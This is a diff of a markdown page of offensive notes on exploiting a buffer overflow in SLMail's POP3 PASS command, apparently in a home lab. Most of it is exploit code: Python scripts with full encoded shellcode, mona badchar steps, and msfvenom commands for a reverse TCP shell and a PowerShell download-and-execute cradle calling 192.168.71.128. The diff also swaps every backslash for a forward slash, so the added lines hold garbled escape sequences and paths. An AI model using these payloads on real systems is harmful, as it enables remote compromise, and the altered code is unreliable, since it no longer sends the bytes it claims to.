@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Offensive security notes for SLMail, with practical commands, exploitation
   workflow, validation steps, and pentesting context.
@@ -38,7 +38,7 @@ bcdedit.exe /set {current} nx AlwaysOff
 ```
 
 4. Copy this [script ](https://www.immunityinc.com/products/debugger/) to a.py file:
-5. Paste the script into `c:\Program Files\Immunity Inc\Immunity Debugger\PyCommands`
+5. Paste the script into `c:/Program Files/Immunity Inc/Immunity Debugger/PyCommands`
 6. Finalement on devra installer [slmail](https://slmail.software.informer.com/download/) :
 
 ![](<../../../.gitbook/assets/Pasted image 20231215185617.png>)
@@ -66,7 +66,7 @@ import socket
 import sys 
 
 if len(sys.argv) != 2:
-    print("\n[!] Usage: exploit.py <length>")
+    print("/n[!] Usage: exploit.py <length>")
     exit(1)
 
 ip_address = "192.168.71.139"
@@ -81,9 +81,9 @@ def exploit():
 
     banner = s.recv(1024)
     
-    s.send(b"USER jordan" + b'\r\n')
+    s.send(b"USER jordan" + b'/r/n')
     response = s.recv(1024)
-    s.send(b"PASS " + b"A"*total_length + b' \r\n')
+    s.send(b"PASS " + b"A"*total_length + b' /r/n')
     s.close()
 
 if __name__ == '__main__':
@@ -123,9 +123,9 @@ def exploit():
 
     banner = s.recv(1024)
     
-    s.send(b"USER jordan" + b'\r\n')
+    s.send(b"USER jordan" + b'/r/n')
     response = s.recv(1024)
-    s.send(b"PASS " + payload + b' \r\n')
+    s.send(b"PASS " + payload + b' /r/n')
     s.close()
 
 if __name__ == '__main__':
@@ -164,9 +164,9 @@ def exploit():
 
     banner = s.recv(1024)
     
-    s.send(b"USER jordan" + b'\r\n')
+    s.send(b"USER jordan" + b'/r/n')
     response = s.recv(1024)
-    s.send(b"PASS " + payload + b' \r\n')
+    s.send(b"PASS " + payload + b' /r/n')
     s.close()
 
 if __name__ == '__main__':
@@ -203,9 +203,9 @@ def exploit():
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     s.connect((ip_address, port))
     banner = s.recv(1024)
-    s.send(b"USER jordan" + b'\r\n')
+    s.send(b"USER jordan" + b'/r/n')
     response = s.recv(1024)
-    s.send(b"PASS " + payload + b' \r\n')
+    s.send(b"PASS " + payload + b' /r/n')
     s.close()
 
 if __name__ == '__main__':
@@ -226,7 +226,7 @@ When creating malicious shellcode to exploit the buffer overflow, the target pro
 
 *We use the following command to create a work folder with Mona on the desktop:
 
-<pre><code><strong>!mona config -set workingfolder C:\Users\Jordan\Desktop\Analysis
+<pre><code><strong>!mona config -set workingfolder C:/Users/Jordan/Desktop/Analysis
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216162932.png" alt="" width="563"><figcaption></figcaption></figure>
@@ -234,7 +234,7 @@ When creating malicious shellcode to exploit the buffer overflow, the target pro
 * With the following command, the files are created:
 
 ```
-!mona bytearray -cpb '\x00'
+!mona bytearray -cpb '/x00'
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216164439.png" alt="" width="563"><figcaption></figcaption></figure>
@@ -267,14 +267,14 @@ offset = 4654
 
 before_eip = b"A" * offset 
 eip = b"B" * 4
-after_eip = (b"\x01\x02\x03\x04\x05\x06\x07\x08\x09\x0a\x0b\x0c\x0d\x0e\x0f\x10\x11\x12\x13\x14\x15\x16\x17\x18\x19\x1a\x1b\x1c\x1d\x1e\x1f\x20"
-b"\x21\x22\x23\x24\x25\x26\x27\x28\x29\x2a\x2b\x2c\x2d\x2e\x2f\x30\x31\x32\x33\x34\x35\x36\x37\x38\x39\x3a\x3b\x3c\x3d\x3e\x3f\x40"
-b"\x41\x42\x43\x44\x45\x46\x47\x48\x49\x4a\x4b\x4c\x4d\x4e\x4f\x50\x51\x52\x53\x54\x55\x56\x57\x58\x59\x5a\x5b\x5c\x5d\x5e\x5f\x60"
-b"\x61\x62\x63\x64\x65\x66\x67\x68\x69\x6a\x6b\x6c\x6d\x6e\x6f\x70\x71\x72\x73\x74\x75\x76\x77\x78\x79\x7a\x7b\x7c\x7d\x7e\x7f\x80"
-b"\x81\x82\x83\x84\x85\x86\x87\x88\x89\x8a\x8b\x8c\x8d\x8e\x8f\x90\x91\x92\x93\x94\x95\x96\x97\x98\x99\x9a\x9b\x9c\x9d\x9e\x9f\xa0"
-b"\xa1\xa2\xa3\xa4\xa5\xa6\xa7\xa8\xa9\xaa\xab\xac\xad\xae\xaf\xb0\xb1\xb2\xb3\xb4\xb5\xb6\xb7\xb8\xb9\xba\xbb\xbc\xbd\xbe\xbf\xc0"
-b"\xc1\xc2\xc3\xc4\xc5\xc6\xc7\xc8\xc9\xca\xcb\xcc\xcd\xce\xcf\xd0\xd1\xd2\xd3\xd4\xd5\xd6\xd7\xd8\xd9\xda\xdb\xdc\xdd\xde\xdf\xe0"
-b"\xe1\xe2\xe3\xe4\xe5\xe6\xe7\xe8\xe9\xea\xeb\xec\xed\xee\xef\xf0\xf1\xf2\xf3\xf4\xf5\xf6\xf7\xf8\xf9\xfa\xfb\xfc\xfd\xfe\xff")
+after_eip = (b"/x01/x02/x03/x04/x05/x06/x07/x08/x09/x0a/x0b/x0c/x0d/x0e/x0f/x10/x11/x12/x13/x14/x15/x16/x17/x18/x19/x1a/x1b/x1c/x1d/x1e/x1f/x20"
+b"/x21/x22/x23/x24/x25/x26/x27/x28/x29/x2a/x2b/x2c/x2d/x2e/x2f/x30/x31/x32/x33/x34/x35/x36/x37/x38/x39/x3a/x3b/x3c/x3d/x3e/x3f/x40"
+b"/x41/x42/x43/x44/x45/x46/x47/x48/x49/x4a/x4b/x4c/x4d/x4e/x4f/x50/x51/x52/x53/x54/x55/x56/x57/x58/x59/x5a/x5b/x5c/x5d/x5e/x5f/x60"
+b"/x61/x62/x63/x64/x65/x66/x67/x68/x69/x6a/x6b/x6c/x6d/x6e/x6f/x70/x71/x72/x73/x74/x75/x76/x77/x78/x79/x7a/x7b/x7c/x7d/x7e/x7f/x80"
+b"/x81/x82/x83/x84/x85/x86/x87/x88/x89/x8a/x8b/x8c/x8d/x8e/x8f/x90/x91/x92/x93/x94/x95/x96/x97/x98/x99/x9a/x9b/x9c/x9d/x9e/x9f/xa0"
+b"/xa1/xa2/xa3/xa4/xa5/xa6/xa7/xa8/xa9/xaa/xab/xac/xad/xae/xaf/xb0/xb1/xb2/xb3/xb4/xb5/xb6/xb7/xb8/xb9/xba/xbb/xbc/xbd/xbe/xbf/xc0"
+b"/xc1/xc2/xc3/xc4/xc5/xc6/xc7/xc8/xc9/xca/xcb/xcc/xcd/xce/xcf/xd0/xd1/xd2/xd3/xd4/xd5/xd6/xd7/xd8/xd9/xda/xdb/xdc/xdd/xde/xdf/xe0"
+b"/xe1/xe2/xe3/xe4/xe5/xe6/xe7/xe8/xe9/xea/xeb/xec/xed/xee/xef/xf0/xf1/xf2/xf3/xf4/xf5/xf6/xf7/xf8/xf9/xfa/xfb/xfc/xfd/xfe/xff")
 
 payload = before_eip + eip + after_eip
 
@@ -282,9 +282,9 @@ def exploit():
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     s.connect((ip_address, port))
     banner = s.recv(1024)
-    s.send(b"USER jordan" + b'\r\n')
+    s.send(b"USER jordan" + b'/r/n')
     response = s.recv(1024)
-    s.send(b"PASS " + payload + b' \r\n')
+    s.send(b"PASS " + payload + b' /r/n')
     s.close()
 
 if __name__ == '__main__':
@@ -299,7 +299,7 @@ if __name__ == '__main__':
 
 We now display the command below with the ESP number (preceded by 0x and the comparison with the bytearray.bion) to see the characters that can be interpreted correctly:
 
-<pre><code><strong>!mona compare -a 0x00E8A128 -f C:\Users\Jordan\Desktop\Analysis\bytearray.bin
+<pre><code><strong>!mona compare -a 0x00E8A128 -f C:/Users/Jordan/Desktop/Analysis/bytearray.bin
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216174534.png" alt="" width="563"><figcaption></figcaption></figure>
@@ -307,14 +307,14 @@ We now display the command below with the ESP number (preceded by 0x and the com
 * With this command we indicate not to remove unwanted characters from the bytearray file:
 
 ```
-!mona bytearray -cpb '\x00\x0a'
+!mona bytearray -cpb '/x00/x0a'
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216174847.png" alt="" width="563"><figcaption></figcaption></figure>
 
 * We redo it and it detects new unwanted characters:
 
-<pre><code><strong>!mona compare -a 0x0210A128 -f C:\Users\Jordan\Desktop\Analysis\bytearray.bin
+<pre><code><strong>!mona compare -a 0x0210A128 -f C:/Users/Jordan/Desktop/Analysis/bytearray.bin
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216175436.png" alt=""><figcaption></figcaption></figure>
@@ -322,7 +322,7 @@ We now display the command below with the ESP number (preceded by 0x and the com
 *And we update the bytearray again:
 
 ```
-!mona bytearray -cpb '\x00\x0a\x0d'
+!mona bytearray -cpb '/x00/x0a/x0d'
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216175616.png" alt=""><figcaption></figcaption></figure>
@@ -337,10 +337,10 @@ We now display the command below with the ESP number (preceded by 0x and the com
 After generating the shellcode and identifying the badchars, redirect execution flow to the shellcode. The goal is to overwrite EIP with a memory address that contains a `JMP ESP` instruction, because the shellcode resides in ESP and EIP cannot reliably point to it directly. Use tools such as `mona.py` to search loaded modules for a usable `JMP ESP` opcode. Once the address is found, place it in EIP so execution jumps to ESP and runs the shellcode.
 {% endhint %}
 
-* The command below generates a Windows x86 shell code, using a reverse TCP connection to the IP address 192.168.71.128 on port 443, with a shikata\_ga\_nai encoding and excluding badcharts.
+* The command below generates a Windows x86 shell code, using a reverse TCP connection to the IP address 192.168.71.128 on port 443, with a shikata/_ga/_nai encoding and excluding badcharts.
 
 ```css
-msfvenom -p windows/shell_reverse_tcp --platform windows -a x86 LHOST=192.168.71.128 LPORT=443 -f c -e x86/shikata_ga_nai -b '\x00\x0a\x0d' EXITFUNC=thread
+msfvenom -p windows/shell_reverse_tcp --platform windows -a x86 LHOST=192.168.71.128 LPORT=443 -f c -e x86/shikata_ga_nai -b '/x00/x0a/x0d' EXITFUNC=thread
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231217235542.png" alt="" width="563"><figcaption></figcaption></figure>
@@ -349,7 +349,7 @@ msfvenom -p windows/shell_reverse_tcp --platform windows -a x86 LHOST=192.168.71
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219000022.png" alt=""><figcaption></figcaption></figure>
 
-* We are looking for a jmp esp, which would translate to "\xFF\xE4":
+* We are looking for a jmp esp, which would translate to "/xFF/xE4":
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219000541.png" alt=""><figcaption></figcaption></figure>
 
@@ -378,41 +378,41 @@ offset = 4654
 before_eip = b"A" * offset 
 eip = pack("<L", 0x5f4c4d13)
 
-shellcode = (b"\xba\xb8\x9f\x1f\xa0\xdd\xc3\xd9\x74\x24\xf4\x5f\x31\xc9"
-b"\xb1\x52\x83\xc7\x04\x31\x57\x0e\x03\xef\x91\xfd\x55\xf3"
-b"\x46\x83\x96\x0b\x97\xe4\x1f\xee\xa6\x24\x7b\x7b\x98\x94"
-b"\x0f\x29\x15\x5e\x5d\xd9\xae\x12\x4a\xee\x07\x98\xac\xc1"
-b"\x98\xb1\x8d\x40\x1b\xc8\xc1\xa2\x22\x03\x14\xa3\x63\x7e"
-b"\xd5\xf1\x3c\xf4\x48\xe5\x49\x40\x51\x8e\x02\x44\xd1\x73"
-b"\xd2\x67\xf0\x22\x68\x3e\xd2\xc5\xbd\x4a\x5b\xdd\xa2\x77"
-b"\x15\x56\x10\x03\xa4\xbe\x68\xec\x0b\xff\x44\x1f\x55\x38"
-b"\x62\xc0\x20\x30\x90\x7d\x33\x87\xea\x59\xb6\x13\x4c\x29"
-b"\x60\xff\x6c\xfe\xf7\x74\x62\x4b\x73\xd2\x67\x4a\x50\x69"
-b"\x93\xc7\x57\xbd\x15\x93\x73\x19\x7d\x47\x1d\x38\xdb\x26"
-b"\x22\x5a\x84\x97\x86\x11\x29\xc3\xba\x78\x26\x20\xf7\x82"
-b"\xb6\x2e\x80\xf1\x84\xf1\x3a\x9d\xa4\x7a\xe5\x5a\xca\x50"
-b"\x51\xf4\x35\x5b\xa2\xdd\xf1\x0f\xf2\x75\xd3\x2f\x99\x85"
-b"\xdc\xe5\x0e\xd5\x72\x56\xef\x85\x32\x06\x87\xcf\xbc\x79"
-b"\xb7\xf0\x16\x12\x52\x0b\xf1\xdd\x0b\x54\x81\xb6\x49\x5a"
-b"\x80\xfd\xc7\xbc\xe8\x11\x8e\x17\x85\x88\x8b\xe3\x34\x54"
-b"\x06\x8e\x77\xde\xa5\x6f\x39\x17\xc3\x63\xae\xd7\x9e\xd9"
-b"\x79\xe7\x34\x75\xe5\x7a\xd3\x85\x60\x67\x4c\xd2\x25\x59"
-b"\x85\xb6\xdb\xc0\x3f\xa4\x21\x94\x78\x6c\xfe\x65\x86\x6d"
-b"\x73\xd1\xac\x7d\x4d\xda\xe8\x29\x01\x8d\xa6\x87\xe7\x67"
-b"\x09\x71\xbe\xd4\xc3\x15\x47\x17\xd4\x63\x48\x72\xa2\x8b"
-b"\xf9\x2b\xf3\xb4\x36\xbc\xf3\xcd\x2a\x5c\xfb\x04\xef\x7c"
-b"\x1e\x8c\x1a\x15\x87\x45\xa7\x78\x38\xb0\xe4\x84\xbb\x30"
-b"\x95\x72\xa3\x31\x90\x3f\x63\xaa\xe8\x50\x06\xcc\x5f\x50"
-b"\x03")
+shellcode = (b"/xba/xb8/x9f/x1f/xa0/xdd/xc3/xd9/x74/x24/xf4/x5f/x31/xc9"
+b"/xb1/x52/x83/xc7/x04/x31/x57/x0e/x03/xef/x91/xfd/x55/xf3"
+b"/x46/x83/x96/x0b/x97/xe4/x1f/xee/xa6/x24/x7b/x7b/x98/x94"
+b"/x0f/x29/x15/x5e/x5d/xd9/xae/x12/x4a/xee/x07/x98/xac/xc1"
+b"/x98/xb1/x8d/x40/x1b/xc8/xc1/xa2/x22/x03/x14/xa3/x63/x7e"
+b"/xd5/xf1/x3c/xf4/x48/xe5/x49/x40/x51/x8e/x02/x44/xd1/x73"
+b"/xd2/x67/xf0/x22/x68/x3e/xd2/xc5/xbd/x4a/x5b/xdd/xa2/x77"
+b"/x15/x56/x10/x03/xa4/xbe/x68/xec/x0b/xff/x44/x1f/x55/x38"
+b"/x62/xc0/x20/x30/x90/x7d/x33/x87/xea/x59/xb6/x13/x4c/x29"
+b"/x60/xff/x6c/xfe/xf7/x74/x62/x4b/x73/xd2/x67/x4a/x50/x69"
+b"/x93/xc7/x57/xbd/x15/x93/x73/x19/x7d/x47/x1d/x38/xdb/x26"
+b"/x22/x5a/x84/x97/x86/x11/x29/xc3/xba/x78/x26/x20/xf7/x82"
+b"/xb6/x2e/x80/xf1/x84/xf1/x3a/x9d/xa4/x7a/xe5/x5a/xca/x50"
+b"/x51/xf4/x35/x5b/xa2/xdd/xf1/x0f/xf2/x75/xd3/x2f/x99/x85"
+b"/xdc/xe5/x0e/xd5/x72/x56/xef/x85/x32/x06/x87/xcf/xbc/x79"
+b"/xb7/xf0/x16/x12/x52/x0b/xf1/xdd/x0b/x54/x81/xb6/x49/x5a"
+b"/x80/xfd/xc7/xbc/xe8/x11/x8e/x17/x85/x88/x8b/xe3/x34/x54"
+b"/x06/x8e/x77/xde/xa5/x6f/x39/x17/xc3/x63/xae/xd7/x9e/xd9"
+b"/x79/xe7/x34/x75/xe5/x7a/xd3/x85/x60/x67/x4c/xd2/x25/x59"
+b"/x85/xb6/xdb/xc0/x3f/xa4/x21/x94/x78/x6c/xfe/x65/x86/x6d"
+b"/x73/xd1/xac/x7d/x4d/xda/xe8/x29/x01/x8d/xa6/x87/xe7/x67"
+b"/x09/x71/xbe/xd4/xc3/x15/x47/x17/xd4/x63/x48/x72/xa2/x8b"
+b"/xf9/x2b/xf3/xb4/x36/xbc/xf3/xcd/x2a/x5c/xfb/x04/xef/x7c"
+b"/x1e/x8c/x1a/x15/x87/x45/xa7/x78/x38/xb0/xe4/x84/xbb/x30"
+b"/x95/x72/xa3/x31/x90/x3f/x63/xaa/xe8/x50/x06/xcc/x5f/x50"
+b"/x03")
 
 payload = before_eip + eip + shellcode
 def exploit():
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     s.connect((ip_address, port))
     banner = s.recv(1024)
-    s.send(b"USER jordan" + b'\r\n')
+    s.send(b"USER jordan" + b'/r/n')
     response = s.recv(1024)
-    s.send(b"PASS " + payload + b' \r\n')
+    s.send(b"PASS " + payload + b' /r/n')
     s.close()
 
 if __name__ == '__main__':
@@ -452,41 +452,41 @@ offset = 4654
 before_eip = b"A" * offset 
 eip = pack("<L", 0x5f4c4d13)
 
-shellcode = (b"\xba\xb8\x9f\x1f\xa0\xdd\xc3\xd9\x74\x24\xf4\x5f\x31\xc9"
-b"\xb1\x52\x83\xc7\x04\x31\x57\x0e\x03\xef\x91\xfd\x55\xf3"
-b"\x46\x83\x96\x0b\x97\xe4\x1f\xee\xa6\x24\x7b\x7b\x98\x94"
-b"\x0f\x29\x15\x5e\x5d\xd9\xae\x12\x4a\xee\x07\x98\xac\xc1"
-b"\x98\xb1\x8d\x40\x1b\xc8\xc1\xa2\x22\x03\x14\xa3\x63\x7e"
-b"\xd5\xf1\x3c\xf4\x48\xe5\x49\x40\x51\x8e\x02\x44\xd1\x73"
-b"\xd2\x67\xf0\x22\x68\x3e\xd2\xc5\xbd\x4a\x5b\xdd\xa2\x77"
-b"\x15\x56\x10\x03\xa4\xbe\x68\xec\x0b\xff\x44\x1f\x55\x38"
-b"\x62\xc0\x20\x30\x90\x7d\x33\x87\xea\x59\xb6\x13\x4c\x29"
-b"\x60\xff\x6c\xfe\xf7\x74\x62\x4b\x73\xd2\x67\x4a\x50\x69"
-b"\x93\xc7\x57\xbd\x15\x93\x73\x19\x7d\x47\x1d\x38\xdb\x26"
-b"\x22\x5a\x84\x97\x86\x11\x29\xc3\xba\x78\x26\x20\xf7\x82"
-b"\xb6\x2e\x80\xf1\x84\xf1\x3a\x9d\xa4\x7a\xe5\x5a\xca\x50"
-b"\x51\xf4\x35\x5b\xa2\xdd\xf1\x0f\xf2\x75\xd3\x2f\x99\x85"
-b"\xdc\xe5\x0e\xd5\x72\x56\xef\x85\x32\x06\x87\xcf\xbc\x79"
-b"\xb7\xf0\x16\x12\x52\x0b\xf1\xdd\x0b\x54\x81\xb6\x49\x5a"
-b"\x80\xfd\xc7\xbc\xe8\x11\x8e\x17\x85\x88\x8b\xe3\x34\x54"
-b"\x06\x8e\x77\xde\xa5\x6f\x39\x17\xc3\x63\xae\xd7\x9e\xd9"
-b"\x79\xe7\x34\x75\xe5\x7a\xd3\x85\x60\x67\x4c\xd2\x25\x59"
-b"\x85\xb6\xdb\xc0\x3f\xa4\x21\x94\x78\x6c\xfe\x65\x86\x6d"
-b"\x73\xd1\xac\x7d\x4d\xda\xe8\x29\x01\x8d\xa6\x87\xe7\x67"
-b"\x09\x71\xbe\xd4\xc3\x15\x47\x17\xd4\x63\x48\x72\xa2\x8b"
-b"\xf9\x2b\xf3\xb4\x36\xbc\xf3\xcd\x2a\x5c\xfb\x04\xef\x7c"
-b"\x1e\x8c\x1a\x15\x87\x45\xa7\x78\x38\xb0\xe4\x84\xbb\x30"
-b"\x95\x72\xa3\x31\x90\x3f\x63\xaa\xe8\x50\x06\xcc\x5f\x50"
-b"\x03")
+shellcode = (b"/xba/xb8/x9f/x1f/xa0/xdd/xc3/xd9/x74/x24/xf4/x5f/x31/xc9"
+b"/xb1/x52/x83/xc7/x04/x31/x57/x0e/x03/xef/x91/xfd/x55/xf3"
+b"/x46/x83/x96/x0b/x97/xe4/x1f/xee/xa6/x24/x7b/x7b/x98/x94"
+b"/x0f/x29/x15/x5e/x5d/xd9/xae/x12/x4a/xee/x07/x98/xac/xc1"
+b"/x98/xb1/x8d/x40/x1b/xc8/xc1/xa2/x22/x03/x14/xa3/x63/x7e"
+b"/xd5/xf1/x3c/xf4/x48/xe5/x49/x40/x51/x8e/x02/x44/xd1/x73"
+b"/xd2/x67/xf0/x22/x68/x3e/xd2/xc5/xbd/x4a/x5b/xdd/xa2/x77"
+b"/x15/x56/x10/x03/xa4/xbe/x68/xec/x0b/xff/x44/x1f/x55/x38"
+b"/x62/xc0/x20/x30/x90/x7d/x33/x87/xea/x59/xb6/x13/x4c/x29"
+b"/x60/xff/x6c/xfe/xf7/x74/x62/x4b/x73/xd2/x67/x4a/x50/x69"
+b"/x93/xc7/x57/xbd/x15/x93/x73/x19/x7d/x47/x1d/x38/xdb/x26"
+b"/x22/x5a/x84/x97/x86/x11/x29/xc3/xba/x78/x26/x20/xf7/x82"
+b"/xb6/x2e/x80/xf1/x84/xf1/x3a/x9d/xa4/x7a/xe5/x5a/xca/x50"
+b"/x51/xf4/x35/x5b/xa2/xdd/xf1/x0f/xf2/x75/xd3/x2f/x99/x85"
+b"/xdc/xe5/x0e/xd5/x72/x56/xef/x85/x32/x06/x87/xcf/xbc/x79"
+b"/xb7/xf0/x16/x12/x52/x0b/xf1/xdd/x0b/x54/x81/xb6/x49/x5a"
+b"/x80/xfd/xc7/xbc/xe8/x11/x8e/x17/x85/x88/x8b/xe3/x34/x54"
+b"/x06/x8e/x77/xde/xa5/x6f/x39/x17/xc3/x63/xae/xd7/x9e/xd9"
+b"/x79/xe7/x34/x75/xe5/x7a/xd3/x85/x60/x67/x4c/xd2/x25/x59"
+b"/x85/xb6/xdb/xc0/x3f/xa4/x21/x94/x78/x6c/xfe/x65/x86/x6d"
+b"/x73/xd1/xac/x7d/x4d/xda/xe8/x29/x01/x8d/xa6/x87/xe7/x67"
+b"/x09/x71/xbe/xd4/xc3/x15/x47/x17/xd4/x63/x48/x72/xa2/x8b"
+b"/xf9/x2b/xf3/xb4/x36/xbc/xf3/xcd/x2a/x5c/xfb/x04/xef/x7c"
+b"/x1e/x8c/x1a/x15/x87/x45/xa7/x78/x38/xb0/xe4/x84/xbb/x30"
+b"/x95/x72/xa3/x31/x90/x3f/x63/xaa/xe8/x50/x06/xcc/x5f/x50"
+b"/x03")
 
-payload = before_eip + eip + b"\x90"*16 + shellcode
+payload = before_eip + eip + b"/x90"*16 + shellcode
 def exploit():
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     s.connect((ip_address, port))
     banner = s.recv(1024)
-    s.send(b"USER jordan" + b'\r\n')
+    s.send(b"USER jordan" + b'/r/n')
     response = s.recv(1024)
-    s.send(b"PASS " + payload + b' \r\n')
+    s.send(b"PASS " + payload + b' /r/n')
     s.close()
 
 if __name__ == '__main__':
@@ -510,7 +510,7 @@ Add this to the end of the script: `PS > Invoke-PowerShellTcp -Reverse -IPAddres
 * Generate the shell code:
 
 ```bash
-msfvenom -p windows/exec CMD="powershell IEX(New-Object Net.WebClient).downloadString('http://192.168.71.128/PS.ps1')" --platform windows -a x86 -f c -e x86/shikata_ga_nai -b '\x00\x0a\x0d' EXITFUNC=thread
+msfvenom -p windows/exec CMD="powershell IEX(New-Object Net.WebClient).downloadString('http://192.168.71.128/PS.ps1')" --platform windows -a x86 -f c -e x86/shikata_ga_nai -b '/x00/x0a/x0d' EXITFUNC=thread
 ```
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231220181646.png" alt=""><figcaption></figcaption></figure>
@@ -530,37 +530,37 @@ offset = 4654
 before_eip = b"A" * offset 
 eip = pack("<L", 0x5f4c4d13)
 
-shellcode = (b"\xdb\xd5\xd9\x74\x24\xf4\xbe\x01\x70\x12\xf1\x5a\x2b\xc9"
-b"\xb1\x45\x83\xc2\x04\x31\x72\x13\x03\x73\x63\xf0\x04\x8f"
-b"\x6b\x76\xe6\x6f\x6c\x17\x6e\x8a\x5d\x17\x14\xdf\xce\xa7"
-b"\x5e\x8d\xe2\x4c\x32\x25\x70\x20\x9b\x4a\x31\x8f\xfd\x65"
-b"\xc2\xbc\x3e\xe4\x40\xbf\x12\xc6\x79\x70\x67\x07\xbd\x6d"
-b"\x8a\x55\x16\xf9\x39\x49\x13\xb7\x81\xe2\x6f\x59\x82\x17"
-b"\x27\x58\xa3\x86\x33\x03\x63\x29\x97\x3f\x2a\x31\xf4\x7a"
-b"\xe4\xca\xce\xf1\xf7\x1a\x1f\xf9\x54\x63\xaf\x08\xa4\xa4"
-b"\x08\xf3\xd3\xdc\x6a\x8e\xe3\x1b\x10\x54\x61\xbf\xb2\x1f"
-b"\xd1\x1b\x42\xf3\x84\xe8\x48\xb8\xc3\xb6\x4c\x3f\x07\xcd"
-b"\x69\xb4\xa6\x01\xf8\x8e\x8c\x85\xa0\x55\xac\x9c\x0c\x3b"
-b"\xd1\xfe\xee\xe4\x77\x75\x02\xf0\x05\xd4\x49\x07\x9b\x63"
-b"\x3f\x07\xa3\x6b\x10\x60\x92\xe0\xff\xf7\x2b\x23\x44\x17"
-b"\xce\xe1\xb1\xb0\x57\x60\x78\xdd\x67\x5f\xbf\xd8\xeb\x55"
-b"\x40\x1f\xf3\x1c\x45\x5b\xb3\xcd\x37\xf4\x56\xf1\xe4\xf5"
-b"\x72\x81\x65\x7d\x18\x13\x09\xe9\x87\xbf\x81\xc9\x0e\x7a"
-b"\x02\x22\xdf\xe1\xc5\x1f\x90\x8b\x43\x05\x4d\x3f\xb4\x8b"
-b"\xf4\xcb\x9a\x44\x92\x51\xa0\x06\x35\xf0\x48\xa3\xec\xd4"
-b"\xf0\x24\x98\x46\x95\xd5\x07\xf2\x36\x5e\xba\x93\xd6\xf9"
-b"\x12\x44\x4f\x72\x17\xfa\xb5\x55\xf8\xcb\xf0\x9b\x28\x1a"
-b"\x35\xe4\x1a\x6b\x08\x3a\x52\xa1\x52\x6d\xc4\x96\x8c\x01"
-b"\x97\x29\xf6\xc8\x57")
+shellcode = (b"/xdb/xd5/xd9/x74/x24/xf4/xbe/x01/x70/x12/xf1/x5a/x2b/xc9"
+b"/xb1/x45/x83/xc2/x04/x31/x72/x13/x03/x73/x63/xf0/x04/x8f"
+b"/x6b/x76/xe6/x6f/x6c/x17/x6e/x8a/x5d/x17/x14/xdf/xce/xa7"
+b"/x5e/x8d/xe2/x4c/x32/x25/x70/x20/x9b/x4a/x31/x8f/xfd/x65"
+b"/xc2/xbc/x3e/xe4/x40/xbf/x12/xc6/x79/x70/x67/x07/xbd/x6d"
+b"/x8a/x55/x16/xf9/x39/x49/x13/xb7/x81/xe2/x6f/x59/x82/x17"
+b"/x27/x58/xa3/x86/x33/x03/x63/x29/x97/x3f/x2a/x31/xf4/x7a"
+b"/xe4/xca/xce/xf1/xf7/x1a/x1f/xf9/x54/x63/xaf/x08/xa4/xa4"
+b"/x08/xf3/xd3/xdc/x6a/x8e/xe3/x1b/x10/x54/x61/xbf/xb2/x1f"
+b"/xd1/x1b/x42/xf3/x84/xe8/x48/xb8/xc3/xb6/x4c/x3f/x07/xcd"
+b"/x69/xb4/xa6/x01/xf8/x8e/x8c/x85/xa0/x55/xac/x9c/x0c/x3b"
+b"/xd1/xfe/xee/xe4/x77/x75/x02/xf0/x05/xd4/x49/x07/x9b/x63"
+b"/x3f/x07/xa3/x6b/x10/x60/x92/xe0/xff/xf7/x2b/x23/x44/x17"
+b"/xce/xe1/xb1/xb0/x57/x60/x78/xdd/x67/x5f/xbf/xd8/xeb/x55"
+b"/x40/x1f/xf3/x1c/x45/x5b/xb3/xcd/x37/xf4/x56/xf1/xe4/xf5"
+b"/x72/x81/x65/x7d/x18/x13/x09/xe9/x87/xbf/x81/xc9/x0e/x7a"
+b"/x02/x22/xdf/xe1/xc5/x1f/x90/x8b/x43/x05/x4d/x3f/xb4/x8b"
+b"/xf4/xcb/x9a/x44/x92/x51/xa0/x06/x35/xf0/x48/xa3/xec/xd4"
+b"/xf0/x24/x98/x46/x95/xd5/x07/xf2/x36/x5e/xba/x93/xd6/xf9"
+b"/x12/x44/x4f/x72/x17/xfa/xb5/x55/xf8/xcb/xf0/x9b/x28/x1a"
+b"/x35/xe4/x1a/x6b/x08/x3a/x52/xa1/x52/x6d/xc4/x96/x8c/x01"
+b"/x97/x29/xf6/xc8/x57")
 
-payload = before_eip + eip + b"\x83\xEC\x10" + shellcode
+payload = before_eip + eip + b"/x83/xEC/x10" + shellcode
 def exploit():
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     s.connect((ip_address, port))
     banner = s.recv(1024)
-    s.send(b"USER jordan" + b'\r\n')
+    s.send(b"USER jordan" + b'/r/n')
     response = s.recv(1024)
-    s.send(b"PASS " + payload + b' \r\n')
+    s.send(b"PASS " + payload + b' /r/n')
     s.close()
 
 if __name__ == '__main__':
